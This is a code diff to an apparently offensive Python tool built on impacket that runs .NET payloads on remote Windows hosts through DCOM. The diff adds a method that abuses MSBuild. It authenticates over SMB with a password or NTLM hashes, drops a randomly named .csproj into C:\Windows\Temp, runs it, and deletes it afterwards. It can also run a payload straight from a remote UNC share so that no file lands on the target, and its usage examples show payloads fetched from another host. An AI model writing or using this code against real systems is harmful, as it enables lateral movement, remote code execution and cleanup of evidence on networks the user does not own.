@@ -425,6 +425,78 @@ class DCOMDotNetLoader:
         else:
             return self._exec_assembly_temp(assembly_bytes)
             
+    def execute_via_msbuild(self, csproj_bytes: bytes, smb_share: str = None) -> bool:
+        r"""
+        Execute .NET code using MSBuild (LOLBin)
+        
+        Options:
+        1. If smb_share specified: Execute from UNC path (no file on disk)
+        2. If no smb_share: Upload to temp, execute, delete
+        """
+        if smb_share:
+            return self._exec_msbuild_unc(smb_share)
+        else:
+            return self._exec_msbuild_temp(csproj_bytes)
+            
+    def _exec_msbuild_unc(self, smb_share: str) -> bool:
+        r"""Execute MSBuild from UNC path"""
+        logger.info("Executing MSBuild from UNC: " + smb_share)
+        
+        command = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe " + smb_share
+        
+        return self.execute_shellcommand(command)
+        
+    def _exec_msbuild_temp(self, csproj_bytes: bytes) -> bool:
+        r"""Execute MSBuild from temp location"""
+        from impacket.smbconnection import SMBConnection
+        import random
+        import string
+        import time
+        
+        filename = ''.join(random.choices(string.ascii_lowercase, k=8)) + '.csproj'
+        remote_path = "C:\\Windows\\Temp\\" + filename
+        smb_path = "Windows\\Temp\\" + filename
+        
+        logger.info("Writing csproj to " + remote_path + "...")
+        
+        try:
+            smb = SMBConnection(self.target, self.target)
+            smb.login(self.username, self.password, self.domain, self.lmhash, self.nthash)
+            
+            share = "C$"
+            tid = smb.connectTree(share)
+            fid = smb.createFile(tid, smb_path)
+            smb.writeFile(tid, fid, csproj_bytes)
+            smb.closeFile(tid, fid)
+            
+            logger.info("[+] csproj written")
+            
+            command = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe " + remote_path
+            success = self.execute_shellcommand(command)
+            
+            # Wait for MSBuild to complete before cleanup
+            logger.info("[*] Waiting for execution to complete...")
+            time.sleep(5)
+            
+            # Cleanup
+            logger.info("Cleaning up...")
+            try:
+                smb.deleteFile(share, smb_path)
+                logger.info("[+] File deleted")
+            except Exception as e:
+                logger.warning("[-] Cleanup failed: " + str(e))
+                
+            smb.disconnectTree(tid)
+            smb.close()
+            
+            return success
+            
+        except Exception as e:
+            logger.error("[-] SMB operation failed: " + str(e))
+            import traceback
+            traceback.print_exc()
+            return False
+            
     def _exec_assembly_unc(self, assembly_bytes: bytes, smb_share: str) -> bool:
         r"""Execute assembly from UNC path"""
         logger.info(f"Executing assembly from UNC: {smb_share}")
@@ -493,9 +565,20 @@ def main():
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog=r'''
 Examples:
-  %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -a payload.dll -m installutil -s '\\192.168.1.5\share\payload.dll'
+  # InstallUtil with temp file (uploads DLL, executes, deletes)
   %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -a payload.dll -m installutil
-  %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -c 'whoami'
+  
+  # InstallUtil with UNC path (no file on target)
+  %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -a payload.dll -m installutil -s '\\192.168.1.5\share\payload.dll'
+  
+  # MSBuild with temp file (uploads csproj, executes, deletes)
+  %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -a payload.csproj -m msbuild
+  
+  # MSBuild with UNC path (no file on target)
+  %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -a payload.csproj -m msbuild -s '\\192.168.1.5\share\payload.csproj'
+  
+  # Direct command execution
+  %(prog)s 192.168.1.10 -d CORP -u admin -p 'Pass' -c 'whoami' -m mmc
         '''
     )
     parser.add_argument('target', help='Target IP/hostname')
@@ -503,13 +586,14 @@ Examples:
     parser.add_argument('-u', '--username', required=True, help='Username')
     parser.add_argument('-p', '--password', default='', help='Password')
     parser.add_argument('-H', '--hashes', help='NTLM hashes')
-    parser.add_argument('-a', '--assembly', help='.NET assembly file')
+    parser.add_argument('-a', '--assembly', help='.NET assembly file (DLL for installutil, csproj for msbuild)')
     parser.add_argument('-c', '--command', help='Command to execute')
-    parser.add_argument('-s', '--smb-share', help='UNC path for assembly')
+    parser.add_argument('-s', '--smb-share', help='UNC path for remote file (no file written to target)')
     parser.add_argument('-m', '--method', default='mmc', 
-                        choices=['mmc', 'shellwindows', 'shellbrowser', 'installutil'],
+                        choices=['mmc', 'shellwindows', 'shellbrowser', 'installutil', 'msbuild'],
                         help='Execution method (default: mmc)')
     parser.add_argument('-v', '--verbose', action='store_true', help='Verbose output')
+    parser.add_argument('--delay', type=int, default=5, help='Delay in seconds before cleanup (default: 5)')
     
     args = parser.parse_args()
     
@@ -529,19 +613,27 @@ Examples:
         
     try:
         if args.command:
+            # Direct command execution
             success = loader.execute_shellcommand(args.command, args.method)
             
         elif args.assembly:
+            # Read assembly/csproj file
             with open(args.assembly, 'rb') as f:
-                assembly_bytes = f.read()
+                file_bytes = f.read()
                 
             if args.method == 'installutil':
                 success = loader.execute_assembly_via_installutil(
-                    assembly_bytes, 
+                    file_bytes, 
+                    args.smb_share
+                )
+            elif args.method == 'msbuild':
+                success = loader.execute_via_msbuild(
+                    file_bytes,
                     args.smb_share
                 )
             else:
-                success = loader.execute_assembly_via_installutil(assembly_bytes)
+                # Default to installutil for other DCOM methods
+                success = loader.execute_assembly_via_installutil(file_bytes)
         else:
             logger.error("Specify --command or --assembly")
             success = False
